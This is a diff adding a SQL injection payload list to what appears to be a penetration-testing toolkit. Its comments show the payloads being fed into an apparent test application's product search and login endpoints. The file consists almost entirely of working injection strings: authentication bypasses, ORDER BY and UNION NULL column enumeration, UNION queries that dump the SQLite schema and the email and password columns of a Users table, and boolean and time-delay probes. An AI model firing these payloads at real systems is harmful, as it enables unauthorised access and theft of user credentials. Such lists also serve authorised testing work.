@@ -1,0 +1,61 @@
+# SQL injection payloads — authentication bypass, column enumeration, UNION data exfiltration.
+# Feed one per request into the guarded engine:
+#   python3 scripts/vh http GET "http://target/rest/products/search?q=PAYLOAD" --program <slug>
+#   python3 scripts/vh http POST http://target/rest/user/login -H "Content-Type: application/json" --data '{"email":"PAYLOAD","password":"x"}' --allow-state-changing
+# NOTE (SQLite): `--` is only a comment when followed by a space or end-of-input. Use `-- ` or `/*`.
+# NOTE (parens): if the query wraps input in parens like ((name LIKE '%q%' OR ...)), close them first: `'))`.
+
+# --- authentication bypass (email field) ---
+' OR 1=1--
+' OR '1'='1
+' OR '1'='1'--
+' OR '1'='1'#
+" OR "1"="1
+" OR "1"="1"--
+admin'--
+admin' OR '1'='1'--
+' OR ''='
+') OR ('1'='1
+
+# --- ORDER BY column enumeration ---
+' ORDER BY 1--
+' ORDER BY 2--
+' ORDER BY 3--
+' ORDER BY 4--
+' ORDER BY 5--
+' ORDER BY 6--
+' ORDER BY 7--
+' ORDER BY 8--
+' ORDER BY 9--
+' ORDER BY 10--
+' ORDER BY 11--
+' ORDER BY 12--
+
+# --- UNION NULL probes (match the SELECT column count exactly) ---
+' UNION SELECT NULL--
+' UNION SELECT NULL,NULL--
+' UNION SELECT NULL,NULL,NULL--
+' UNION SELECT NULL,NULL,NULL,NULL--
+' UNION SELECT NULL,NULL,NULL,NULL,NULL--
+' UNION SELECT NULL,NULL,NULL,NULL,NULL,NULL--
+' UNION SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL--
+' UNION SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL--
+' UNION SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL--
+' UNION SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL--
+' UNION SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL--
+' UNION SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL--
+
+# --- UNION data exfiltration (SQLite; adjust column positions to the app's SELECT) ---
+' UNION SELECT sql,2,3,4,5,6,7,8,9,10 FROM sqlite_master--
+' UNION SELECT name,2,3,4,5,6,7,8,9,10 FROM sqlite_master WHERE type='table'--
+' UNION SELECT tbl_name,2,3,4,5,6,7,8,9,10 FROM sqlite_master WHERE type='table'--
+' UNION SELECT sql,2,3,4,5,6,7,8,9,10 FROM sqlite_master WHERE name='Users'--
+' UNION SELECT email,password,3,4,5,6,7,8,9,10 FROM Users--
+
+# --- boolean / error based ---
+' AND 1=1--
+' AND 1=2--
+' AND (SELECT 1)=1--
+' AND (SELECT 1)=2--
+' AND 1234=LIKE('ABCDEFG',UPPER(HEX(RANDOMBLOB(500000000/2))))--
+' AND 1=(SELECT COUNT(*) FROM sqlite_master)--
